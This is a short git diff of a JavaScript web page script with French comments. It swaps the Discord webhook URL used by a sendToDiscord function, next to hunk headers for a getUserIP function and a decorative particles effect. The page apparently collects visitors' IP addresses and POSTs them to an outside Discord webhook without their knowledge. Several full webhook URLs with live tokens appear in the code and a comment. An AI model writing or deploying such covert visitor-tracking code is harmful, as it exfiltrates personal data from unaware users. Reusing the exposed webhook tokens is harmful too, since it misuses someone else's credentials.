@@ -15,7 +15,7 @@ async function getUserIP() {
 // Fonction pour envoyer les données au webhook Discord
 function sendToDiscord(embed) {
     // Remplace 'https://discord.com/api/webhooks/1476306272642142259/zI0ZVSbqLifJebnFlckrzVFICyCCHQjnh1ZwQ2PetAmrO-jGpBd5HYD20K6Ku24CP-0d' par ton véritable URL de webhook Discord
-    const webhookUrl = 'https://discord.com/api/webhooks/1476383181186924654/l9OqNrulJT6YI2RTr_8JpWdvC5KlAqcvZPgw_dyXFCeoiOMEenBZVW01idBClARy9dey';
+    const webhookUrl = 'https://discord.com/api/webhooks/1476659131745046713/20rgBtST7WmbAHgAeHur6jT8K5nR1i-jV4leEh5hXE7ut1dHEP84NFBjk1pd1cQsDelC';
 
     fetch(webhookUrl, {
         method: 'POST',
@@ -154,3 +154,4 @@ particlesJS('particles-js', {
     "retina_detect": true
 
 });
+
